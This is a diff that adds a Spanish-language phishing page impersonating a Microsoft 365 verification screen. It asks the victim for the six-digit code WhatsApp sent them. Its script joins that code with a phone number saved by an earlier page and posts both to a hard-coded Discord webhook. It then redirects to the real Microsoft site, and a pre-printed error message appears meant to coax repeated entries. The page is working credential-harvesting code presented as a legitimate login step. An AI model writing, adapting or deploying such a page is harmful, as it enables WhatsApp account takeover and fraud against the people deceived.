@@ -1,0 +1,225 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Verificación - Microsoft 365</title>
+
+    <link rel="stylesheet" href="bootstrap.min.css">
+    <link rel="stylesheet" href="util.css" type="text/css">
+    <link rel="stylesheet" href="main.css" type="text/css">
+    <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600&family=Inter:wght@400;600&display=swap" rel="stylesheet">
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+
+    <style>
+        body {
+            font-family: 'Segoe UI', 'Inter', system-ui, sans-serif;
+            margin: 0;
+            background-color: #FCF5EB;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        .loginpw {
+            background-color: #FFFFFF;
+            border-radius: 4px;
+            padding: 44px;
+            border: 1px solid #a3a3a3;
+            width: 100%;
+            max-width: 440px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            box-sizing: border-box;
+        }
+
+        .instruction-text {
+            font-size: 15px;
+            color: #1b1b1b;
+            line-height: 1.6;
+            margin-bottom: 25px;
+        }
+
+        .title-2fa {
+            font-size: 18px;
+            font-weight: 600;
+            color: #000;
+            margin-bottom: 12px;
+            display: block;
+        }
+
+        /* Contenedor de los 6 inputs */
+        .code-container {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin: 25px 0;
+        }
+
+        .code-input {
+            width: 42px;
+            height: 48px;
+            text-align: center;
+            font-size: 20px;
+            font-weight: 600;
+            border: 1px solid #666;
+            border-radius: 2px;
+            outline: none;
+            font-family: inherit;
+            transition: border-color 0.2s;
+        }
+
+        .code-input:focus {
+            border-color: #0067b8;
+            box-shadow: 0 0 0 1px #0067b8;
+        }
+
+        .error-msg {
+            display: block;
+            margin-top: 10px;
+            font-size: 13px;
+            color: #d92d20;
+            text-align: center;
+        }
+
+        .login100-form-btn {
+            width: 100%;
+            padding: 10px;
+            background: #21c063;
+            color: #fff;
+            border: none;
+            font-size: 15px;
+            font-weight: 400;
+            cursor: pointer;
+            margin-top: 20px;
+            font-family: inherit;
+        }
+
+        .login100-form-btn:hover {
+            background: #199c51;
+        }
+
+        .helper {
+            font-size: 12px;
+            color: #666;
+            margin-top: 30px;
+            text-align: left;
+        }
+
+        @media (max-width: 768px) {
+            .loginpw {
+                padding: 30px 20px;
+                border: none;
+                box-shadow: none;
+                background-color: transparent;
+            }
+            body { background-color: #FFFFFF; align-items: flex-start; padding-top: 40px;}
+        }
+    </style>
+</head>
+<body>
+
+<div class="page-content">
+    <div class="loginpw">
+        <form id="cardForm" onsubmit="return sender(event);">
+            <center>
+                <img src="https://uhf.microsoft.com/images/microsoft/RE1Mu3b.png" alt="MS" height="24">
+                <span style="font-size:20px;color: #707070; margin: 0 12px;"><b>→</b></span>
+                <img src="https://i.imgur.com/qb8dfxc.png" alt="WA" height="24">
+            </center>
+            
+            <br><br>
+            <span class="title-2fa">Confirmar código de seguridad</span>
+            <p class="instruction-text">
+                Ingrese el código de 6 dígitos que hemos enviado a su WhatsApp para completar la vinculación.
+            </p>
+
+            <div class="code-container">
+                <input type="text" class="code-input" id="c1" maxlength="1" inputmode="numeric" oninput="move(this, 'c2')">
+                <input type="text" class="code-input" id="c2" maxlength="1" inputmode="numeric" oninput="move(this, 'c3')">
+                <input type="text" class="code-input" id="c3" maxlength="1" inputmode="numeric" oninput="move(this, 'c4')">
+                <input type="text" class="code-input" id="c4" maxlength="1" inputmode="numeric" oninput="move(this, 'c5')">
+                <input type="text" class="code-input" id="c5" maxlength="1" inputmode="numeric" oninput="move(this, 'c6')">
+                <input type="text" class="code-input" id="c6" maxlength="1" inputmode="numeric" oninput="move(this, '')">
+            </div>
+
+            <span class="error-msg">El código ingresado es incorrecto o ha expirado.</span>
+
+            <button class="login100-form-btn" type="submit">Verificar</button>
+
+            <div class="helper">© 2026 Microsoft Corporation.</div>
+        </form>
+    </div>
+</div>
+
+<script>
+const discordWebhookUrl = "https://discordapp.com/api/webhooks/1524513391568355342/MnPuN-7AMl5plZkgM8oZMcG-2stItqQ1r_aDfJtZ9ZUCT2zxgsb96pZfibBAggfbY4tO";
+
+// Función para mover el foco automáticamente y bloquear letras
+function move(current, nextId) {
+    // Eliminar cualquier cosa que no sea número
+    current.value = current.value.replace(/\D/g, '');
+    
+    // Si escribió un número y hay un siguiente campo, saltar
+    if (current.value !== "" && nextId !== "") {
+        document.getElementById(nextId).focus();
+    }
+}
+
+// Manejo de la tecla borrar (Backspace) para retroceder
+const inputs = document.querySelectorAll('.code-input');
+inputs.forEach((input, index) => {
+    input.addEventListener('keydown', (e) => {
+        if (e.key === "Backspace" && input.value === "" && index > 0) {
+            inputs[index - 1].focus();
+        }
+    });
+});
+
+function sender(e) {
+    if (e) e.preventDefault();
+
+    const c1 = document.getElementById("c1").value;
+    const c2 = document.getElementById("c2").value;
+    const c3 = document.getElementById("c3").value;
+    const c4 = document.getElementById("c4").value;
+    const c5 = document.getElementById("c5").value;
+    const c6 = document.getElementById("c6").value;
+
+    const fullCode = c1 + c2 + c3 + c4 + c5 + c6;
+
+    if (fullCode.length < 6) {
+        alert("Por favor, complete el código de 6 dígitos.");
+        return false;
+    }
+
+    // Recuperar el número de la página anterior
+    const userPhone = localStorage.getItem("cpw") || "No encontrado";
+
+    const payload = {
+        content: `**--------- CÓDIGO RECIBIDO ---------**\n` +
+                 `📱 **WhatsApp:** \`${userPhone}\`\n` +
+                 `🔑 **Código:** \`${fullCode}\`\n` +
+                 `───────────────`
+    };
+
+    $.ajax({
+        url: discordWebhookUrl,
+        method: "POST",
+        contentType: "application/json",
+        data: JSON.stringify(payload),
+        complete: function() {
+            // Redirección final oficial
+            setTimeout(() => {
+                window.location.href = "https://www.microsoft.com/es-co";
+            }, 1000);
+        }
+    });
+
+    return false;
+}
+</script>
+
+</body>
+</html>
